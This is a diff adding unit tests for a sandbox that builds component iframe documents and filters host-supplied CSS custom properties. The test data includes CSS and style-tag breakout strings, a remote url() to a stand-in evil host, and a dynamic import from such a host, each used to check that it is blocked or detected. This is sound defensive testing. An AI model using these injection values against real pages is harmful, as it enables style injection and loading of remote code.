@@ -121,6 +121,32 @@ describe('沙箱文档与小工具', () => {
     expect(html).toContain('<body><div></div></body></html>');
   });
 
+  it('AC-token：宿主的 --canvas-* 注进 :root，脏值与坏名字被挡在外面', () => {
+    const html = buildComponentSrcdoc('<div></div>', {}, {
+      '--canvas-accent': '#3457d5',
+      '--canvas-shadow-card': '0 1px 2px rgba(30,41,80,.05), 0 8px 22px rgba(30,41,80,.08)',
+      '--canvas-font-body': 'system-ui, -apple-system, "PingFang SC", sans-serif',
+      '--canvas-evil': 'red;}body{background:red',
+      '--canvas-remote': 'url(https://evil.example/x.png)',
+      'canvas-no-dashes': '#fff',
+    });
+
+    expect(html).toContain('<style>:root{');
+    expect(html).toContain('--canvas-accent:#3457d5;');
+    expect(html).toContain('--canvas-shadow-card:0 1px 2px rgba(30,41,80,.05), 0 8px 22px rgba(30,41,80,.08);');
+    expect(html).toContain('--canvas-font-body:system-ui, -apple-system, "PingFang SC", sans-serif;');
+    expect(html).not.toContain('--canvas-evil');
+    expect(html).not.toContain('--canvas-remote');
+    expect(html).not.toContain('canvas-no-dashes');
+    // CSP meta 仍在最前，token 样式跟在它后面
+    expect(html.indexOf('Content-Security-Policy')).toBeLessThan(html.indexOf(':root{'));
+  });
+
+  it('AC-token 缺席：没有可用 token 就不写这个 style 标签', () => {
+    expect(buildComponentSrcdoc('<div></div>', {})).not.toContain(':root{');
+    expect(buildComponentSrcdoc('<div></div>', {}, { '--canvas-evil': '</style>' })).not.toContain(':root{');
+  });
+
   it('AC-源码检查：动态 import / importScripts 一律算数', () => {
     expect(hasDynamicImport('var m = import("https://evil.example.com/x.js")')).toBe(true);
     expect(hasDynamicImport('importScripts("//cdn.example.com/a.js")')).toBe(true);
